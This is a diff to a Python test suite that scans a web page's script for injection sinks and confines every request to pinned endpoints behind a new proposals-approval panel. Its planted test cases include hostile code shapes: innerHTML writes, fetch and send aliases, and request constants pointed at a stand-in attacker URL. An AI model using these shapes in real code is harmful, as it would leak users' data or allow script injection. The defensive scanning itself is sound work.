@@ -7,6 +7,13 @@ exfiltration paths run through it. The browser half is tests/web/test_answer.py.
 scan is a lint over our own code, not a proof: it reads the text, so a sink reached
 through a computed property name (`el[name] = value`) is reported only because the
 scan also refuses computed member assignment.
+
+Since M1 PR 15 the page also lists proposals and approves them (tests/web/
+test_proposals_panel.py). Every request still leaves through one `fetch`, inside
+`send()`, and every `send()` names ASK, PROPOSALS or proposalPath(), whose text is
+pinned here: a proposal's id, from a response, reaches a path only as 32 lower-case hex
+digits. The script may create buttons, besides list items and spans, and the panel
+starts hidden.
 """
 
 from __future__ import annotations
@@ -40,8 +47,14 @@ ALLOWED_ELEMENTS = frozenset(
         "ol", "dl", "dt", "dd", "span",
     }
 )  # fmt: skip
-# Elements app.js may create. The text of each is set through textContent.
-CREATED_ELEMENTS = frozenset({"li", "span"})
+# Elements app.js may create. The text of each is set through textContent. A button
+# approves a proposal (M1 PR 15).
+CREATED_ELEMENTS = frozenset({"li", "span", "button"})
+PANEL_LABEL = (
+    "Proposed by the model with the answer above. Nothing runs until you approve it,"
+    " and approving one stores it; nothing is sent. Check every recipient and every"
+    " line first: characters that do not show are marked, such as [U+200B]."
+)
 
 
 class Page(HTMLParser):
@@ -186,6 +199,21 @@ def test_question_box_sends_nothing_without_the_script() -> None:
     assert box.get("autocomplete") == "off", box
 
 
+def test_the_proposals_panel_starts_hidden_and_says_what_it_is() -> None:
+    # M1 PR 15: the panel lists the answer's proposals; until then it is hidden, and its
+    # label says that nothing runs before the advisor approves.
+    page = parse(index_html())
+    [section] = [attrs for attrs in page.all("section") if attrs.get("id") == "proposals"]
+    assert "hidden" in section, section
+    [label] = [attrs for attrs in page.all("p") if attrs.get("id") == "proposals-label"]
+    assert label.get("class") == "output-label", label
+    [status] = [attrs for attrs in page.all("p") if attrs.get("id") == "proposals-status"]
+    assert (status.get("role"), status.get("aria-live")) == ("status", "polite"), status
+    assert [attrs for attrs in page.all("ol") if attrs.get("id") == "proposal-list"]
+    text = " ".join(index_html().split())
+    assert PANEL_LABEL in text, "the panel's label changed"
+
+
 def test_grounding_wording() -> None:
     # The number guard proves provenance, not truth (threat model, path 7; PR 9 sec-9).
     for name in ("index.html", "app.js"):
@@ -248,12 +276,33 @@ SINKS = {
     "computed assignment": r"\]\s*(?:(?:[-+*/%&|^]|\?\?|\*\*|<<|>>>?|&&|\|\|)?=(?!=)|\+\+|--)",
     "computed call": r"\]\s*(?:\?\.\s*)?(?:\(|\.\s*(?:call|apply|bind)\b)",
     "fetch alias": r"\bfetch\b(?!\s*\()",
+    # send() is the one way out (M1 PR 15): no alias, no other name for it.
+    "send alias": r"\bsend\b(?!\s*\()",
     "createElement alias": r"\bcreateElement\b(?!\s*\()",
     "unicode escape": r"\\u",
     "block comment": r"/\*",
 }
 CREATE_ELEMENT = re.compile(r"\bcreateElement\s*\(\s*(?:\"([a-z]+)\"|'([a-z]+)'|([^)]*))\)")
 FETCH = re.compile(r"\bfetch\s*\(\s*([^,)]*)")
+# The one fetch sits in send(target, method, body) and takes its target as it is.
+SEND_FUNCTION = "function send(target, method, body) {"
+# Every call of send() but its definition, with its first argument (one level of
+# parentheses inside it, for proposalPath's).
+SEND = re.compile(r"(?<!function )\bsend\s*\(\s*((?:[^,()]|\([^()]*\))*)")
+SEND_TARGET = re.compile(
+    r"ASK|PROPOSALS|proposalPath\(\s*[A-Za-z_$][\w$.]*\s*,\s*\"(?:approve|redeem)\"\s*\)"
+)
+ASK_CONSTANT = 'const ASK = "/api/ask";'
+PROPOSALS_CONSTANT = 'const PROPOSALS = "/api/proposals";'
+PROPOSAL_ID_CONSTANT = "const PROPOSAL_ID = /^[0-9a-f]{32}$/;"
+# The one path built from a response's value: the id only as 32 lower-case hex digits,
+# the verb one of two; anything else is /api/proposals, which answers GET only.
+PROPOSAL_PATH = (
+    "function proposalPath(id, action) {"
+    ' const verb = action === "redeem" ? "redeem" : "approve";'
+    " return PROPOSAL_ID.test(id) ? `${PROPOSALS}/${id}/${verb}` : PROPOSALS;"
+    " }"
+)
 LINE_COMMENT = re.compile(r"^\s*//.*$", re.MULTILINE)
 
 
@@ -270,11 +319,29 @@ def scan(source: str) -> list[str]:
         tag = match.group(1) or match.group(2)
         if tag not in CREATED_ELEMENTS:
             found.append(f"createElement tag: {match.group(0)!r}")
+    flat = " ".join(body.split())
     for match in FETCH.finditer(body):
-        if match.group(1).strip() != "ASK":
+        if match.group(1).strip() != "target" or SEND_FUNCTION not in flat:
             found.append(f"fetch target: {match.group(0)!r}")
-    if re.search(r"\bASK\b", body) and not re.search(r"\bconst ASK = \"/api/ask\";", body):
+    for match in SEND.finditer(body):
+        if not SEND_TARGET.fullmatch(match.group(1).strip()):
+            found.append(f"send target: {match.group(0)!r}")
+    # Exactly one declaration each (review finding T11 of #54): a second, shadowing one in
+    # an inner scope would pass a check for the right one alone.
+    declared = {
+        name: len(re.findall(rf"\b(?:const|let|var)\s+{name}\b", body))
+        for name in ("ASK", "PROPOSALS")
+    }
+    if re.search(r"\bASK\b", body) and (ASK_CONSTANT not in flat or declared["ASK"] != 1):
         found.append("ASK constant: not /api/ask")
+    if re.search(r"\bPROPOSALS\b", body) and (
+        PROPOSALS_CONSTANT not in flat or declared["PROPOSALS"] != 1
+    ):
+        found.append("PROPOSALS constant: not /api/proposals")
+    if re.search(r"\bproposalPath\b", body) and (
+        PROPOSAL_PATH not in flat or PROPOSAL_ID_CONSTANT not in flat
+    ):
+        found.append("proposalPath: not the pinned function")
     return found
 
 
@@ -361,6 +428,8 @@ PLANTED = [
     ("computed call", "el[k].apply(el, args);"),
     ("fetch alias", "const f = fetch; f(x);"),
     ("fetch alias", "fetch.call(null, x);"),
+    ("send alias", "const s = send; s(x);"),
+    ("send alias", "send.call(null, x);"),
     ("createElement alias", "const c = document.createElement.bind(document);"),
     ("unicode escape", "el.\\u0069nnerHTML = x;"),
     ("block comment", 'const a = "/*"; out.innerHTML = x; const b = "*/";'),
@@ -370,7 +439,40 @@ PLANTED = [
     ("createElement tag", "document.createElement(tag);"),
     ("fetch target", "fetch(x);"),
     ("fetch target", "fetch('/api/ask', {});"),
-    ("ASK constant", f'const ASK = "{ATTACKER_URL}";\nfetch(ASK, {{}});'),
+    ("fetch target", "fetch(ASK, {});"),
+    # The right target, outside send().
+    ("fetch target", "function go(target) { return fetch(target, {}); }"),
+    ("send target", 'send(x, "GET");'),
+    ("send target", 'send("/api/ask", "POST", body);'),
+    ("send target", 'send(`${PROPOSALS}/${id}/approve`, "POST");'),
+    ("send target", 'send(proposalPath(id, verb), "POST");'),
+    ("send target", 'send(proposalPath(id, "delete"), "POST");'),
+    ("send target", 'send(PROPOSALS + "/x", "GET");'),
+    ("ASK constant", f'const ASK = "{ATTACKER_URL}";\nsend(ASK, "POST");'),
+    ("PROPOSALS constant", f'const PROPOSALS = "{ATTACKER_URL}";\nsend(PROPOSALS, "GET");'),
+    # The right constant, shadowed in an inner scope (review finding T11 of #54).
+    (
+        "PROPOSALS constant",
+        (
+            f'{PROPOSALS_CONSTANT}\nfunction f() {{ const PROPOSALS = "{ATTACKER_URL}";'
+            ' send(PROPOSALS, "GET"); }'
+        ),
+    ),
+    ("ASK constant", f'{ASK_CONSTANT}\n{{ let ASK = "{ATTACKER_URL}"; send(ASK, "POST"); }}'),
+    (
+        "proposalPath",
+        (
+            "function proposalPath(id, action) { return `${PROPOSALS}/${id}/${action}`; }\n"
+            'send(proposalPath(item.proposal_id, "approve"), "POST");'
+        ),
+    ),
+    (
+        "proposalPath",
+        (
+            f"{PROPOSAL_PATH}\nconst PROPOSAL_ID = /./;\n"
+            'send(proposalPath(item.proposal_id, "approve"), "POST");'
+        ),
+    ),
     ("innerHTML", "out.innerHTML = x; // a trailing comment does not hide it"),
 ]
 
@@ -383,7 +485,14 @@ def test_scan_reports_a_planted_sink(rule: str, planted: str) -> None:
 
 def test_every_rule_has_a_planted_shape() -> None:
     planted = {rule for rule, _ in PLANTED}
-    rules = set(SINKS) | {"createElement tag", "fetch target", "ASK constant"}
+    rules = set(SINKS) | {
+        "createElement tag",
+        "fetch target",
+        "send target",
+        "ASK constant",
+        "PROPOSALS constant",
+        "proposalPath",
+    }
     assert rules == planted, sorted(rules ^ planted)
 
 
@@ -396,7 +505,15 @@ def test_every_rule_has_a_planted_shape() -> None:
         "document.getElementById('answer').textContent = x;",
         "document.createElement('li');",
         'document.createElement("span");',
-        'const ASK = "/api/ask";\nfetch(ASK, { method: "POST" });',
+        'document.createElement("button");',
+        "function send(target, method, body) {\n  return fetch(target, { method });\n}",
+        'const ASK = "/api/ask";\nsend(ASK, "POST", { question });',
+        'const PROPOSALS = "/api/proposals";\nsend(PROPOSALS, "GET");',
+        (
+            f"{PROPOSALS_CONSTANT}\n{PROPOSAL_ID_CONSTANT}\n{PROPOSAL_PATH}\n"
+            'send(proposalPath(item.proposal_id, "approve"), "POST");\n'
+            'send(proposalPath(item.proposal_id, "redeem"), "POST", { token });'
+        ),
         "if (a[0] === b) {}",
         "const label = KINDS[item.kind];",
         "setTimeout(() => go(), 1);",
@@ -414,10 +531,15 @@ def test_app_js_has_no_sink() -> None:
     source = (STATIC / "app.js").read_text(encoding="utf-8")
     body = code(source)
     # Non-vacuity: the scan reads the real script, which renders through textContent,
-    # creates its list items, and asks through exactly one fetch of the constant.
+    # creates its list items, spans and buttons, and asks through exactly one fetch, in
+    # send(), whose callers name each of the four targets (M1 PR 15).
     assert len(re.findall(r"\.textContent\s*=", body)) >= 8, "the script renders nothing"
-    assert len(FETCH.findall(body)) == 1, FETCH.findall(body)
+    assert FETCH.findall(body) == ["target"], FETCH.findall(body)
     assert {m.group(1) or m.group(2) for m in CREATE_ELEMENT.finditer(body)} == CREATED_ELEMENTS
+    targets = {" ".join(match.group(1).split()) for match in SEND.finditer(body)}
+    assert {"ASK", "PROPOSALS"} <= targets, targets
+    assert any('"approve")' in target for target in targets), targets
+    assert any('"redeem")' in target for target in targets), targets
     assert scan(source) == [], "\n".join(scan(source))
 
 
